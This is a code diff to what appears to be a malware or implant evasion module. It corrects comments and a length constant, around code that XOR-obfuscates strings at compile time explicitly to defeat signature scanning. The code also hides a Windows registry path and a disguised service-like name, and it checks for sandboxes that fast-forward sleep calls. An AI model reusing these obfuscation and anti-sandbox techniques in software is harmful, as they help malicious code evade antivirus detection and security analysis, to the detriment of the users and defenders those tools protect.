@@ -35,7 +35,7 @@
  * key belongs to them — defeating automated `strings`-based signature matching.
  * ─────────────────────────────────────────────────────────────────────────── */            
 
- // Generate a random key at compile time which is used as the initial hash
+ // Compile-time XOR seed for string obfuscation; not a hash and not random.
 constexpr int RandomCompileTimeSeed(void)
 {
     return '0' * -40271 +
@@ -47,9 +47,9 @@ constexpr int RandomCompileTimeSeed(void)
         __TIME__[0] * 36000;
 };
 
-// Compile-time seed generation for variation per build hashing, ensuring variability across different compilations
-// Modulo 0xFF to ensure the seed fits within a byte, which is sufficient for our hashing needs
-// % 0xFE + 1 gives range [1, 254] — never 0, which would make XOR a no-op
+// Compile-time XOR seed generation for per-build string obfuscation.
+// The derivation has 1-second __TIME__ resolution, so it is not random.
+// % 0xFE + 1 gives range [1, 254] — never 0, which would make XOR a no-op.
 static constexpr auto XOR_SEED = (RandomCompileTimeSeed() % 0xFE) + 1;
 #define E(c) ((BYTE)((unsigned char)(c) ^ XOR_SEED))
 
@@ -70,7 +70,7 @@ static const BYTE kObf_wuauctl[] = {
 
 
 /* Registry key: "Software\Microsoft\Windows\CurrentVersion\Explorer\RecentDocs"
- * (62 bytes — no null terminator in array; length supplied separately) */
+ * (61 bytes — no null terminator in array; length supplied separately) */
 static const BYTE kObf_RegKey[] = {
     E('S'),E('o'),E('f'),E('t'),E('w'),E('a'),E('r'),E('e'),
     E('\\'),E('M'),E('i'),E('c'),E('r'),E('o'),E('s'),E('o'),
@@ -81,7 +81,7 @@ static const BYTE kObf_RegKey[] = {
     E('e'),E('r'),E('\\'),E('R'),E('e'),E('c'),E('e'),E('n'),
     E('t'),E('D'),E('o'),E('c'),E('s')
 };
-#define kObf_RegKey_LEN 62
+#define kObf_RegKey_LEN 61
 
 /* ── typedefs ─────────────────────────────────────────────────────────────── */
 
@@ -271,14 +271,15 @@ BOOL Evasion_CheckSleepForwarding(DWORD ms) {
 
     if (!pSleep || !pGTC) return FALSE;
 
-    /* Threshold: 90% of requested sleep — proportional tolerance regardless of ms value. */
+    /* Threshold = ms - ms/10: at least 90% of the request; for ms < 10 it is
+     * 100%, and non-multiples of 10 round above 90%. */
     ULONGLONG threshold = (ULONGLONG)(ms - ms / 10);
 
     ULONGLONG before = pGTC();
     pSleep(ms);
     ULONGLONG elapsed = pGTC() - before;
 
-    return (elapsed < threshold);   /* elapsed < 90% of ms → time was accelerated */
+    return (elapsed < threshold);   /* elapsed below the ms - ms/10 threshold */
 }
 
 
